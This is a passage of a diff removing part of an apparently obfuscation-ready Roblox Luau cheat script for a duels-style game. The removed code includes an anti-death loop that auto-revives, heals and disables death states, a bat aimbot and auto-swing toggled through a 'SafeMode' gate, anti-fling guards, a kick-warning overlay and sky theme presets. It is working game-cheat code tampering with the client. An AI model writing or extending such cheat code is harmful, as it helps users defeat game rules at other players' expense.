-            if AntiDie.healthConn then AntiDie.healthConn:Disconnect(); AntiDie.healthConn = nil end
-            AntiDie.loop = RunService.Heartbeat:Connect(LPH_NO_VIRTUALIZE(function()
-                if not AntiDie.enabled then return end
-                local char = LP.Character
-                if not char then return end
-                local hum = char:FindFirstChildOfClass("Humanoid")
-                local root = char:FindFirstChild("HumanoidRootPart")
-                if not hum then return end
-                if hum.Health <= 0 then _adAutoRevive()
-                elseif hum.Health <= AntiDie.config.healthThreshold then _adSuperHeal(hum)
-                elseif hum.Health < (hum.MaxHealth or 100) then _adSuperHeal(hum) end
-                _adPreventDamage(root, hum)
-            end))
-            if LP.Character then _adAttachHealth(LP.Character) end
-            if AntiDie.charConn then AntiDie.charConn:Disconnect(); AntiDie.charConn = nil end
-            AntiDie.charConn = LP.CharacterAdded:Connect(function(char)
-                if not AntiDie.enabled then return end
-                task.wait(0.05)
-                _adAttachHealth(char)
-                local hum = char:FindFirstChildOfClass("Humanoid")
-                if hum then _adSuperHeal(hum) end
-            end)
-        end
-
-        stopAntiDie = function()
-            _G._VynxAntiDie = false
-            AntiDie.enabled = false
-            if AntiDie.loop then AntiDie.loop:Disconnect(); AntiDie.loop = nil end
-            if AntiDie.healthConn then AntiDie.healthConn:Disconnect(); AntiDie.healthConn = nil end
-            if AntiDie.charConn then AntiDie.charConn:Disconnect(); AntiDie.charConn = nil end
-            pcall(function()
-                local char = LP.Character
-                local hum = char and char:FindFirstChildOfClass("Humanoid")
-                if not hum then return end
-                hum:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
-                hum:SetStateEnabled(Enum.HumanoidStateType.Ragdoll, true)
-                hum:SetStateEnabled(Enum.HumanoidStateType.FallingDown, true)
-                hum.BreakJointsOnDeath = true
-                if hum.MaxHealth == math.huge or hum.MaxHealth <= 0 then
-                    hum.MaxHealth = 100
-                    hum.Health = math.min(hum.Health, 100)
-                end
-            end)
-        end
-
-        _G._CandyAntiDie = AntiDie
-        _G.startAntiDie  = startAntiDie
-        _G.stopAntiDie   = stopAntiDie
-
-        local lastDie = nil
-        hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            local want = _G._VynxAntiDie == true
-            if want == lastDie then return end
-            lastDie = want
-            if want then startAntiDie() else stopAntiDie() end
-        end))
-    end
-
-    do
-        local SafeMode = {
-            Enabled = false, Actions = {}, _connections = {}, _running = false, _lastCheck = 0,
-            _state = { countdown = false, holding = false, timerPhase = "unknown", timerStartUsed = false,
-                timerRoundSeen = false, timerSawInactive = false, timerInactiveSince = nil },
-        }
-        _G._CandySafeMode = SafeMode
-
-        local SafeGui = LP:FindFirstChildOfClass("PlayerGui") or LP:WaitForChild("PlayerGui")
-        local CARRY_MARKERS = { Stealing = true, Carrying = true, IsCarrying = true, HoldingBrainrot = true, HasBrainrot = true }
-        local safeGuarded = { "Bat Aimbot", "Auto Swing" }
-
-        local function safeDisconnect(connection)
-            if connection then pcall(function() connection:Disconnect() end) end
-        end
-
-        local safeTimerLabel = nil
-        local function safeResolveTimerLabel()
-            if safeTimerLabel and safeTimerLabel.Parent then return safeTimerLabel end
-            safeTimerLabel = nil
-            local top = SafeGui:FindFirstChild("DuelsMachineTopFrame", true)
-            local timer = top and top:FindFirstChild("Timer", true)
-            local label = timer and timer:FindFirstChild("Label", true)
-            if label and label:IsA("TextLabel") then safeTimerLabel = label end
-            return safeTimerLabel
-        end
-
-        function SafeMode:IsHoldingBrainrotFast()
-            for marker in pairs(CARRY_MARKERS) do
-                if LP:GetAttribute(marker) == true then return true end
-            end
-            local character = LP.Character
-            if not character then return false end
-            for marker in pairs(CARRY_MARKERS) do
-                if character:GetAttribute(marker) == true then return true end
-            end
-            return false
-        end
-
-        function SafeMode:IsHoldingBrainrot()
-            for marker in pairs(CARRY_MARKERS) do
-                if LP:GetAttribute(marker) == true then return true end
-            end
-            local character = LP.Character
-            if not character then return false end
-            for marker in pairs(CARRY_MARKERS) do
-                if character:GetAttribute(marker) == true then return true end
-                local value = character:FindFirstChild(marker, true)
-                if value and value:IsA("BoolValue") and value.Value then return true end
-            end
-            return false
-        end
-
-        function SafeMode:IsRoundCountdownActive()
-            local state = self._state
-            local function inactive()
-                state.timerInactiveSince = state.timerInactiveSince or os.clock()
-                if os.clock() - state.timerInactiveSince >= 0.75 then
-                    state.timerPhase = "inactive"
-                    state.timerStartUsed = false
-                    state.timerRoundSeen = false
-                    state.timerSawInactive = true
-                end
-                return false
-            end
-            local label = safeResolveTimerLabel()
-            if not label then return inactive() end
-            local node = label
-            while node and node ~= SafeGui do
-                if node:IsA("GuiObject") and not node.Visible then return inactive() end
-                if node:IsA("ScreenGui") and not node.Enabled then return inactive() end
-                node = node.Parent
-            end
-            local text = tostring(label.Text or ""):upper():gsub("<.->", ""):gsub("%s+", "")
-            state.timerInactiveSince = nil
-            if text == "READY" or text == "STARTING" or text == "GETREADY" then
-                state.timerPhase, state.timerStartUsed, state.timerRoundSeen = "starting", true, false
-                return true
-            end
-            if text == "GO" or text == "FIGHT" then
-                state.timerPhase, state.timerStartUsed, state.timerRoundSeen = "round", true, true
-                return false
-            end
-            local minutes, seconds = text:match("^(%d+):(%d+)$")
-            if minutes and seconds then
-                local total = tonumber(minutes) * 60 + tonumber(seconds)
-                if total <= 0 then
-                    state.timerPhase, state.timerStartUsed, state.timerRoundSeen, state.timerSawInactive = "inactive", false, false, true
-                else
-                    state.timerPhase, state.timerStartUsed, state.timerRoundSeen = "round", true, true
-                end
-                return false
-            end
-            local number = tonumber(text)
-            if not number then return false end
-            if number > 10 then
-                state.timerPhase, state.timerStartUsed, state.timerRoundSeen = "round", true, true
-                return false
-            end
-            if number <= 0 then
-                if state.timerRoundSeen then
-                    state.timerPhase, state.timerStartUsed, state.timerRoundSeen, state.timerSawInactive = "inactive", false, false, true
-                end
-                return false
-            end
-            if state.timerRoundSeen or (state.timerStartUsed and state.timerPhase ~= "starting") then return false end
-            if state.timerPhase == "starting" then return true end
-            if not state.timerStartUsed and state.timerSawInactive then
-                state.timerPhase, state.timerStartUsed, state.timerSawInactive = "starting", true, false
-                return true
-            end
-            return false
-        end
-
-        function SafeMode:GetBlockReason()
-            if not self.Enabled then return nil end
-            if self._state.countdown then return "ROUND COUNTDOWN" end
-            if self._state.holding then return "BRAINROT HELD" end
-            return nil
-        end
-
-        function SafeMode:BindAction(name, getter, setter, conflicts)
-            self.Actions[name] = { get = getter, set = setter, conflicts = conflicts or {} }
-        end
-        function SafeMode:_disable(action)
-            local entry = self.Actions[action]
-            if entry then pcall(entry.set, false) end
-        end
-        function SafeMode:Request(action, wantsOn)
-            local entry = self.Actions[action]
-            if not entry then return false, "UNBOUND ACTION" end
-            if wantsOn ~= true then self:_disable(action); return true end
-            local reason = self:GetBlockReason()
-            if reason then self:_disable(action); return false, reason end
-            for _, other in ipairs(entry.conflicts) do self:_disable(other) end
-            entry.set(true)
-            return true
-        end
-        function SafeMode:Toggle(action)
-            local entry = self.Actions[action]
-            return entry and self:Request(action, not entry.get()) or false
-        end
-
-        function SafeMode:Evaluate()
-            local state = self._state
-            local countdown = self:IsRoundCountdownActive()
-            local holding = self:IsHoldingBrainrot()
-            state.countdown, state.holding = countdown, holding
-            self.Enabled = (_G._VynxSafeMode == true)
-            if not self.Enabled then return end
-            local reason = self:GetBlockReason()
-            if not reason then return end
-            for action, entry in pairs(self.Actions) do
-                if entry.get() then self:_disable(action) end
-            end
-        end
-
-        function SafeMode:SetEnabled(enabled)
-            _G._VynxSafeMode = enabled == true
-            self.Enabled = _G._VynxSafeMode
-            if VisualSetters and VisualSetters.SafeMode then
-                pcall(VisualSetters.SafeMode, self.Enabled)
-            end
-            if self.Enabled then
-                self._state.countdown, self._state.holding = false, false
-                self:Evaluate()
-            end
-        end
-
-        function SafeMode:_watchCarryState()
-            local function evaluateSoon()
-                task.defer(function()
-                    if SafeMode._running and _G._VynxSafeMode == true then
-                        pcall(function() SafeMode:Evaluate() end)
-                    end
-                end)
-            end
-            for marker in pairs(CARRY_MARKERS) do
-                self._connections["player_" .. marker] = LP:GetAttributeChangedSignal(marker):Connect(evaluateSoon)
-            end
-            local function watchCharacter(character)
-                for key, connection in pairs(self._connections) do
-                    if key:sub(1, 5) == "char_" then
-                        safeDisconnect(connection)
-                        self._connections[key] = nil
-                    end
-                end
-                if not character then return end
-                for marker in pairs(CARRY_MARKERS) do
-                    self._connections["char_attr_" .. marker] = character:GetAttributeChangedSignal(marker):Connect(evaluateSoon)
-                end
-                self._connections.char_added = character.DescendantAdded:Connect(function(item)
-                    if item:IsA("Tool") or CARRY_MARKERS[item.Name] then evaluateSoon() end
-                end)
-                self._connections.char_removed = character.DescendantRemoving:Connect(function(item)
-                    if item:IsA("Tool") or CARRY_MARKERS[item.Name] then evaluateSoon() end
-                end)
-            end
-            self._connections.character = hubConnect(LP.CharacterAdded, function(character)
-                watchCharacter(character)
-                evaluateSoon()
-            end)
-            watchCharacter(LP.Character)
-        end
-
-        function SafeMode:Start()
-            if self._running then return self end
-            self._running = true
-            self:_watchCarryState()
-            self._connections.monitor = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-                if _G._VynxSafeMode ~= true or os.clock() - SafeMode._lastCheck < 0.1 then return end
-                SafeMode._lastCheck = os.clock()
-                pcall(function() SafeMode:Evaluate() end)
-            end))
-            self.Enabled = (_G._VynxSafeMode == true)
-            if self.Enabled then self:Evaluate() end
-            return self
-        end
-
-        SafeMode:BindAction("Bat Aimbot",
-            function() return autoBatToggled == true or _G._VezyBatAimbotOn == true end,
-            function(on)
-                autoBatToggled = on and true or false
-                _G._VezyBatAimbotOn = autoBatToggled
-                if on then
-                    if _G.VezyStartBatAimbotDispatch then pcall(_G.VezyStartBatAimbotDispatch) end
-                else
-                    if _G.VezyStopBatAimbot then pcall(_G.VezyStopBatAimbot) end
-                end
-                if VisualSetters and VisualSetters.AutoBat then pcall(VisualSetters.AutoBat, autoBatToggled) end
-            end)
-
-
-        SafeMode:BindAction("Auto Swing",
-            function() return autoSwingEnabled == true or _G._VezyAutoSwingEnabled == true end,
-            function(on)
-                autoSwingEnabled = on and true or false
-                _G._VezyAutoSwingEnabled = autoSwingEnabled
-                if VisualSetters and VisualSetters.AutoSwing then pcall(VisualSetters.AutoSwing, autoSwingEnabled) end
-            end)
-
-        local safeGateAt, safeGateValue = 0, false
-        local function safeGateBlocked()
-            if _G._VynxSafeMode ~= true then return false end
-            local now = os.clock()
-            if now - safeGateAt < 0.015 then return safeGateValue end
-            safeGateAt = now
-            local state = SafeMode._state
-            local countdown, holding = false, false
-            pcall(function() countdown = SafeMode:IsRoundCountdownActive() end)
-            pcall(function() holding = SafeMode:IsHoldingBrainrotFast() or state.holding == true end)
-            state.countdown, state.holding = countdown, holding
-            safeGateValue = countdown or holding
-            return safeGateValue
-        end
-        local function safeForceStop()
-            for _, name in ipairs(safeGuarded) do
-                local entry = SafeMode.Actions[name]
-                if entry and entry.get() then SafeMode:_disable(name) end
-            end
-        end
-
-        SafeMode.IsLocked = safeGateBlocked
-        SafeMode.GateBlocked = safeGateBlocked
-        SafeMode.ForceStop = safeForceStop
-        _G._CandySafeIsLocked = safeGateBlocked
-        _G._CandySafeGateBlocked = safeGateBlocked
-        _G._CandySafeForceStop = safeForceStop
-
-        _G._RaVeSafeMode = {
-            IsLocked = safeGateBlocked,
-            SetEnabled = function(on) SafeMode:SetEnabled(on) end,
-            HoldingBrainrot = function() return SafeMode:IsHoldingBrainrot() end,
-            ForceStop = safeForceStop,
-            GetBlockReason = function() return SafeMode:GetBlockReason() end,
-        }
-        SafeMode:Start()
-    end
-
-    do
-        local KW = {
-            enabled = _G._VynxKickWarning == true,
-            active = false,
-            wasLow = false,
-            generation = 0,
-            gui = nil,
-            connection = nil,
-        }
-        _G._VexDuelsKickWarningState = KW
-
-        local function destroyWarning()
-            KW.generation = KW.generation + 1
-            KW.active = false
-            if KW.gui then pcall(function() KW.gui:Destroy() end); KW.gui = nil end
-        end
-
-        local function showWarning()
-            if KW.active or not KW.enabled then return end
-            KW.active = true
-            KW.generation = KW.generation + 1
-            local myGeneration = KW.generation
-            local DURATION = 2.35
-            local FRAME_W, FRAME_H = 420, 52
-            local parent = (gui and gui.Parent) or LP:FindFirstChildOfClass("PlayerGui")
-            if not parent then KW.active = false; return end
-
-            local warningGui = Instance.new("ScreenGui")
-            warningGui.Name = "VexDuelsKickWarning"
-            warningGui.ResetOnSpawn = false
-            warningGui.IgnoreGuiInset = true
-            warningGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
-            warningGui.DisplayOrder = 99999
-            warningGui.Parent = parent
-            KW.gui = warningGui
-
-            local frame = Instance.new("Frame")
-            frame.Name = "WarningFrame"
-            frame.Size = UDim2.new(0, FRAME_W, 0, FRAME_H)
-            frame.Position = UDim2.new(0.5, -FRAME_W / 2, 0, -60)
-            frame.BackgroundColor3 = Color3.fromRGB(180, 30, 30)
-            frame.BorderSizePixel = 0
-            frame.ClipsDescendants = true
-            frame.Parent = warningGui
-            Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 12)
-            local edge = Instance.new("UIStroke", frame)
-            edge.Color = Color3.fromRGB(255, 80, 80)
-            edge.Thickness = 2
-            edge.Transparency = 0.12
-
-            local fill = Instance.new("Frame")
-            fill.Name = "FillFrame"
-            fill.Size = UDim2.new(0, 0, 1, 0)
-            fill.BackgroundColor3 = Color3.fromRGB(28, 165, 78)
-            fill.BorderSizePixel = 0
-            fill.ZIndex = 2
-            fill.Parent = frame
-            Instance.new("UICorner", fill).CornerRadius = UDim.new(0, 12)
-
-            local icon = Instance.new("TextLabel")
-            icon.Name = "WarningIcon"
-            icon.Size = UDim2.new(0, 38, 1, 0)
-            icon.Position = UDim2.new(0, 8, 0, 0)
-            icon.BackgroundTransparency = 1
-            icon.Text = "!"
-            icon.TextColor3 = Color3.fromRGB(255, 255, 255)
-            icon.Font = Enum.Font.GothamBlack
-            icon.TextSize = 28
-            icon.TextXAlignment = Enum.TextXAlignment.Center
-            icon.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-            icon.TextStrokeTransparency = 0.2
-            icon.ZIndex = 3
-            icon.Parent = frame
-
-            local text = Instance.new("TextLabel")
-            text.Name = "WarningText"
-            text.Size = UDim2.new(1, -58, 1, 0)
-            text.Position = UDim2.new(0, 52, 0, 0)
-            text.BackgroundTransparency = 1
-            text.Text = "DONT COLLECT"
-            text.TextColor3 = Color3.fromRGB(255, 255, 255)
-            text.Font = Enum.Font.GothamBlack
-            text.TextSize = 16
-            text.TextXAlignment = Enum.TextXAlignment.Left
-            text.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
-            text.TextStrokeTransparency = 0.2
-            text.ZIndex = 3
-            text.Parent = frame
-
-            TweenService:Create(frame, TweenInfo.new(0.4, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {
-                Position = UDim2.new(0.5, -FRAME_W / 2, 0, 18)
-            }):Play()
-
-            task.spawn(function()
-                local started = tick()
-                while KW.active and KW.generation == myGeneration and warningGui.Parent do
-                    local char = LP.Character
-                    local hum = char and char:FindFirstChildOfClass("Humanoid")
-                    if not hum or hum.WalkSpeed >= 25 then break end
-                    local progress = math.clamp((tick() - started) / DURATION, 0, 1)
-                    fill.Size = UDim2.new(progress, 0, 1, 0)
-                    if progress >= 1 then break end
-                    task.wait()
-                end
-                if KW.generation ~= myGeneration or not warningGui.Parent then return end
-                TweenService:Create(frame, TweenInfo.new(0.3, Enum.EasingStyle.Quad, Enum.EasingDirection.In), {
-                    Position = UDim2.new(0.5, -FRAME_W / 2, 0, -60),
-                    BackgroundTransparency = 1,
-                }):Play()
-                TweenService:Create(text, TweenInfo.new(0.2), {TextTransparency = 1}):Play()
-                TweenService:Create(icon, TweenInfo.new(0.2), {TextTransparency = 1}):Play()
-                task.wait(0.35)
-                if KW.generation == myGeneration then
-                    pcall(function() warningGui:Destroy() end)
-                    KW.gui = nil
-                    KW.active = false
-                end
-            end)
-        end
-
-        _G._VexDuelsKickWarningSet = function(on)
-            KW.enabled = on == true
-            _G._VynxKickWarning = KW.enabled
-            if not KW.enabled then
-                destroyWarning()
-            else
-                local char = LP.Character
-                local hum = char and char:FindFirstChildOfClass("Humanoid")
-                KW.wasLow = hum and hum.WalkSpeed < 25 or false
-            end
-        end
-        _G._VexDuelsDestroyKickWarning = destroyWarning
-
-        KW.connection = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            if KW.enabled ~= (_G._VynxKickWarning == true) then
-                _G._VexDuelsKickWarningSet(_G._VynxKickWarning == true)
-            end
-            local char = LP.Character
-            local hum = char and char:FindFirstChildOfClass("Humanoid")
-            if not hum then return end
-            if _G._RaVeSafeMode and _G._RaVeSafeMode.IsLocked then
-                local ok, locked = pcall(_G._RaVeSafeMode.IsLocked)
-                if ok and locked then
-                    if KW.active then destroyWarning() end
-                    KW.wasLow = false
-                    return
-                end
-            end
-            local low = hum.WalkSpeed < 25
-            if not KW.enabled then
-                KW.wasLow = low
-                return
-            end
-            if low ~= KW.wasLow then
-                KW.wasLow = low
-                if low then showWarning() end
-            end
-        end))
-
-        _G._VexDuelsKickWarningRuntime = {
-            Destroy = function()
-                destroyWarning()
-                if KW.connection then pcall(function() KW.connection:Disconnect() end); KW.connection = nil end
-                _G._VexDuelsKickWarningRuntime = nil
-            end,
-        }
-        _G._VexDuelsKickWarningSet(KW.enabled)
-    end
-
-    do
-        local AG = _G._AceGuards or {}
-        _G._AceGuards = AG
-        _G._CandyGuards = AG
-        AG.autoDie = false
-        AG.autoFling = false
-        AG.prevAim = false
-        AG.last = 0
-
-        local function guardFlingApi()
-            return _G._AceAntiFling or _G._CandyAntiFling
-        end
-        local function guardBusy()
-            local st = _G._AceInstaResetState
-            return (st and st.busy and (os.clock() - (st.busyAt or 0)) < 10) or false
-        end
-
-        function AG.DieIsOn()
-            local antiDie = _G._CandyAntiDie
-            return (antiDie and antiDie.enabled == true and antiDie.loop ~= nil) or false
-        end
-        function AG.SetDie(on)
-            on = on and true or false
-            local antiDie = _G._CandyAntiDie
-            local st = _G._AceInstaResetState
-            if st then st.wantDie = nil end
-            if on then
-                if antiDie and antiDie.enabled and not antiDie.loop then antiDie.enabled = false end
-                if type(_G.startAntiDie) == "function" then pcall(_G.startAntiDie)
-                elseif antiDie then antiDie.enabled = true end
-            else
-                if type(_G.stopAntiDie) == "function" then pcall(_G.stopAntiDie)
-                elseif antiDie then antiDie.enabled = false end
-            end
-            if VisualSetters and VisualSetters.AntiDie then pcall(VisualSetters.AntiDie, AG.DieIsOn()) end
-        end
-
-        function AG.FlingIsOn()
-            local api = guardFlingApi()
-            return (api and type(api.IsEnabled) == "function" and api.IsEnabled() == true) or false
-        end
-        function AG.SetFling(on)
-            on = on and true or false
-            local api = guardFlingApi()
-            if api and type(api.SetEnabled) == "function" then pcall(api.SetEnabled, on) end
-            if VisualSetters and VisualSetters.AntiFling then pcall(VisualSetters.AntiFling, on) end
-        end
-
-        function AG.AimOn()
-            return aimActive()
-        end
-
-        function AG.Sync()
-            if guardBusy() then return end
-            local aim = AG.AimOn()
-            if aim then
-                if not AG.DieIsOn() then AG.autoDie = true; AG.SetDie(true) end
-                if not AG.FlingIsOn() then AG.autoFling = true; AG.SetFling(true) end
-            elseif AG.prevAim then
-                if AG.autoDie then AG.autoDie = false; AG.SetDie(false) end
-                if AG.autoFling then AG.autoFling = false; AG.SetFling(false) end
-            end
-            AG.prevAim = aim
-            if VisualSetters and VisualSetters.AntiDie then pcall(VisualSetters.AntiDie, AG.DieIsOn()) end
-            if VisualSetters and VisualSetters.AntiFling then pcall(VisualSetters.AntiFling, AG.FlingIsOn()) end
-        end
-
-        if AG.watch then pcall(function() AG.watch:Disconnect() end); AG.watch = nil end
-        AG.watch = hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function()
-            local now = os.clock()
-            if now - AG.last < 0.15 then return end
-            AG.last = now
-            AG.Sync()
-        end))
-        AG.Sync()
-    end
-
-    _G._VexDuelsGuardsRuntime = {
-        Destroy = function()
-            pcall(function() if _G._AceAntiFling then _G._AceAntiFling.Destroy() end end)
-            pcall(function() if _G.stopAntiDie then _G.stopAntiDie() end end)
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsGuardsRuntime = nil
-        end,
-    }
-
-    if _G._VynxAntiDie == true then startAntiDie() end
-end)()
-
-
-;(function()
-
-    _G._AdaptSkyOrder = _G._VezySkyThemeNames or {
-        "Off","Crimson","Neon City","Amethyst","Golden Hour","Frost Moon","Rose Gold",
-        "Abyss","Matrix","Candy","Retro Sun","Night","Aurora","Sunset","Galaxy","Cyber",
-        "Sakura","Pink Night","Blood Moon","Emerald Dawn","Volcanic","Arctic",
-        "Midnight Ocean","Vaporwave","Toxic","Solar Eclipse","Hellscape","Heaven",
-        "Storm","Sunrise","Deep Space","Lavender Dream","Inferno","Mint Sky",
-    }
-
-    _G._AdaptSkyPresets = {
-        ["Off"]={kind="off"},
-        ["Crimson"]={clock=20.5,brightness=2.1,ambient={160,50,60},outAmb={180,60,70},sky={stars=2500,moon=16,sun=0,moonTex=true},atm={dens=0.55,color={232,52,68},decay={130,20,35},glare=1.6,haze=2.2},clouds={cover=0.45,dens=0.6,color={150,40,55}}},
-        ["Neon City"]={clock=21.5,brightness=2.3,ambient={110,90,170},outAmb={120,100,180},sky={stars=3000,moon=14},atm={dens=0.5,color={90,240,255},decay={255,40,180},glare=2.4,haze=2.6},clouds={cover=0.35,dens=0.55,color={130,110,220}}},
-        ["Amethyst"]={clock=19,brightness=2.4,ambient={150,110,200},outAmb={160,120,210},sky={stars=1800,moon=18,sun=0},atm={dens=0.45,color={170,110,255},decay={90,50,170},glare=1.5,haze=1.9},clouds={cover=0.5,dens=0.5,color={190,150,255}}},
-        ["Golden Hour"]={clock=17.6,brightness=3,ambient={230,180,110},outAmb={240,190,120},sky={sun=24,stars=0,moon=0},atm={dens=0.42,color={255,200,90},decay={255,150,60},glare=2.6,haze=2},clouds={cover=0.45,dens=0.45,color={255,225,170}}},
-        ["Frost Moon"]={clock=23.5,brightness=1.9,ambient={140,170,210},outAmb={150,180,220},sky={stars=5500,moon=26,sun=0,moonTex=true},atm={dens=0.4,color={150,200,255},decay={70,110,180},glare=0.8,haze=1.4}},
-        ["Rose Gold"]={clock=7,brightness=2.9,ambient={230,170,150},outAmb={240,180,160},sky={sun=18,stars=0,moon=0},atm={dens=0.38,color={255,170,150},decay={230,130,110},glare=2,haze=1.8},clouds={cover=0.5,dens=0.4,color={255,215,200}}},
-        ["Abyss"]={clock=0.5,brightness=1.1,ambient={40,50,70},outAmb={50,60,80},sky={stars=9000,moon=10,sun=0},atm={dens=0.7,color={10,25,50},decay={0,10,30},glare=0.2,haze=2.8}},
-        ["Matrix"]={clock=22,brightness=1.8,ambient={70,150,80},outAmb={80,160,90},sky={stars=4000,moon=12,sun=0},atm={dens=0.55,color={30,220,70},decay={10,110,30},glare=1.2,haze=2.4},clouds={cover=0.55,dens=0.7,color={40,110,55}}},
-        ["Candy"]={clock=12.5,brightness=3.4,ambient={220,170,210},outAmb={230,180,220},sky={sun=12,stars=0},atm={dens=0.35,color={255,170,230},decay={170,200,255},glare=1.8,haze=1.7},clouds={cover=0.65,dens=0.45,color={255,235,250}}},
-        ["Retro Sun"]={clock=18.2,brightness=2.5,ambient={210,110,150},outAmb={220,120,160},sky={sun=30,stars=800,moon=0},atm={dens=0.5,color={255,90,140},decay={120,40,200},glare=3,haze=2.6},clouds={cover=0.3,dens=0.5,color={255,150,190}}},
-        ["Night"]={clock=22,brightness=2,ambient={110,100,130},outAmb={120,110,140},sky={stars=4000,moon=18,sun=0,moonTex=true},atm={dens=0.45,color={120,60,180},decay={60,20,100},glare=0.5,haze=1.2}},
-        ["Aurora"]={clock=14,brightness=3,ambient={150,120,150},outAmb={160,130,160},atm={dens=0.55,color={255,80,200},decay={255,20,150},glare=2.5,haze=3},clouds={cover=0.7,dens=0.7,color={255,240,250}}},
-        ["Sunset"]={clock=17.2,brightness=2.5,ambient={170,120,100},outAmb={180,130,110},sky={stars=0,sun=25,moon=0},atm={dens=0.5,color={255,130,60},decay={255,80,30},glare=2,haze=2.5},clouds={cover=0.55,dens=0.55,color={255,200,140}}},
-        ["Galaxy"]={clock=0,brightness=1.5,ambient={70,60,100},outAmb={80,70,110},sky={stars=10000,moon=30,sun=0},atm={dens=0.15,color={40,20,80},decay={20,10,50},glare=0.3,haze=0.5}},
-        ["Cyber"]={clock=21,brightness=2.2,ambient={90,130,170},outAmb={100,140,180},sky={stars=2000,moon=12},atm={dens=0.4,color={0,200,255},decay={150,0,255},glare=2,haze=2},clouds={cover=0.4,dens=0.6,color={100,200,255}}},
-        ["Sakura"]={clock=11,brightness=3.5,ambient={170,150,160},outAmb={180,160,170},sky={sun=8},atm={dens=0.3,color={255,200,220},decay={255,170,200},glare=1,haze=1.5},clouds={cover=0.6,dens=0.4,color={255,250,252}}},
-        ["Pink Night"]={clock=23,brightness=2.2,ambient={120,60,110},outAmb={140,70,120},sky={stars=5000,moon=22,sun=0,moonTex=true},atm={dens=0.5,color={255,80,180},decay={140,30,100},glare=0.7,haze=1.4},clouds={cover=0.3,dens=0.5,color={180,90,150}}},
-        ["Blood Moon"]={clock=22.5,brightness=1.6,ambient={130,40,40},outAmb={150,50,50},sky={stars=1500,moon=28,sun=0,moonTex=true},atm={dens=0.6,color={220,30,30},decay={120,10,10},glare=1.4,haze=2},clouds={cover=0.5,dens=0.7,color={120,30,30}}},
-        ["Emerald Dawn"]={clock=6.5,brightness=2.8,ambient={130,170,140},outAmb={140,180,150},sky={sun=18,moon=0,stars=0},atm={dens=0.4,color={80,200,140},decay={40,150,90},glare=1.8,haze=2.2},clouds={cover=0.5,dens=0.5,color={200,255,220}}},
-        ["Volcanic"]={clock=19,brightness=2,ambient={180,80,40},outAmb={200,90,50},sky={stars=200,sun=12,moon=0},atm={dens=0.75,color={255,60,0},decay={180,20,0},glare=3,haze=3.5},clouds={cover=0.8,dens=0.9,color={120,40,20}}},
-        ["Arctic"]={clock=9,brightness=3.2,ambient={200,220,235},outAmb={210,230,245},sky={sun=10,stars=0,moon=0},atm={dens=0.3,color={180,220,255},decay={140,200,240},glare=1.5,haze=1.8},clouds={cover=0.7,dens=0.6,color={250,253,255}}},
-        ["Midnight Ocean"]={clock=1.5,brightness=1.7,ambient={60,90,130},outAmb={70,100,140},sky={stars=6000,moon=24,sun=0,moonTex=true},atm={dens=0.5,color={20,60,140},decay={10,30,90},glare=0.6,haze=1.5}},
-        ["Vaporwave"]={clock=19.5,brightness=2.4,ambient={180,120,200},outAmb={190,130,210},sky={stars=1000,moon=14},atm={dens=0.45,color={255,100,220},decay={120,60,255},glare=2.2,haze=2.4},clouds={cover=0.5,dens=0.55,color={200,150,255}}},
-        ["Toxic"]={clock=13,brightness=2.5,ambient={140,180,80},outAmb={150,190,90},atm={dens=0.55,color={100,220,40},decay={60,150,20},glare=1.8,haze=2.6},clouds={cover=0.65,dens=0.7,color={180,255,120}}},
-        ["Solar Eclipse"]={clock=12,brightness=0.9,ambient={50,40,60},outAmb={60,50,70},sky={stars=3500,sun=22,moon=0},atm={dens=0.5,color={255,140,40},decay={30,20,40},glare=2.8,haze=1.8}},
-        ["Hellscape"]={clock=18,brightness=1.8,ambient={200,60,30},outAmb={220,70,40},sky={stars=100,sun=30,moon=0},atm={dens=0.85,color={255,30,0},decay={120,0,0},glare=3.5,haze=4},clouds={cover=0.95,dens=0.95,color={80,20,10}}},
-        ["Heaven"]={clock=12,brightness=4,ambient={240,235,210},outAmb={250,245,220},sky={sun=16,moon=0,stars=0},atm={dens=0.25,color={255,250,220},decay={255,240,200},glare=3,haze=1.5},clouds={cover=0.85,dens=0.5,color={255,255,255}}},
-        ["Storm"]={clock=15,brightness=1.4,ambient={90,90,110},outAmb={100,100,120},sky={stars=0,sun=6,moon=0},atm={dens=0.65,color={80,90,120},decay={40,50,80},glare=0.5,haze=3},clouds={cover=0.95,dens=0.95,color={60,65,80}}},
-        ["Sunrise"]={clock=6.2,brightness=2.8,ambient={220,180,130},outAmb={230,190,140},sky={sun=22,stars=0,moon=0},atm={dens=0.45,color={255,180,100},decay={255,140,80},glare=2.4,haze=2.2},clouds={cover=0.4,dens=0.4,color={255,220,180}}},
-        ["Deep Space"]={clock=0,brightness=1,ambient={30,25,50},outAmb={40,35,60},sky={stars=15000,moon=0,sun=0},atm={dens=0.08,color={15,5,40},decay={5,0,20},glare=0.2,haze=0.3}},
-        ["Lavender Dream"]={clock=18.5,brightness=2.6,ambient={180,160,220},outAmb={190,170,230},sky={stars=800,moon=16,sun=0},atm={dens=0.4,color={200,160,255},decay={160,120,220},glare=1.4,haze=1.8},clouds={cover=0.55,dens=0.5,color={220,200,255}}},
-        ["Inferno"]={clock=17.5,brightness=2.2,ambient={220,100,40},outAmb={235,110,50},sky={sun=26,moon=0,stars=0},atm={dens=0.6,color={255,90,20},decay={200,40,0},glare=3,haze=3.2},clouds={cover=0.7,dens=0.7,color={200,80,40}}},
-        ["Mint Sky"]={clock=10,brightness=3.2,ambient={180,230,210},outAmb={190,240,220},sky={sun=10},atm={dens=0.32,color={150,255,210},decay={100,220,180},glare=1.6,haze=1.6},clouds={cover=0.55,dens=0.45,color={240,255,250}}},
-    }
-
-    _G._AdaptSkyMode = _G._VezyCustomSkyMode or _G._AdaptSkyMode or "Off"
-
-    _G._AdaptClearSky = function()
-        for _, v in ipairs(Lighting:GetChildren()) do
-            if v:GetAttribute("_AdaptSky") then pcall(function() v:Destroy() end) end
-        end
-        local terrain = workspace:FindFirstChildOfClass("Terrain")
-        if terrain then
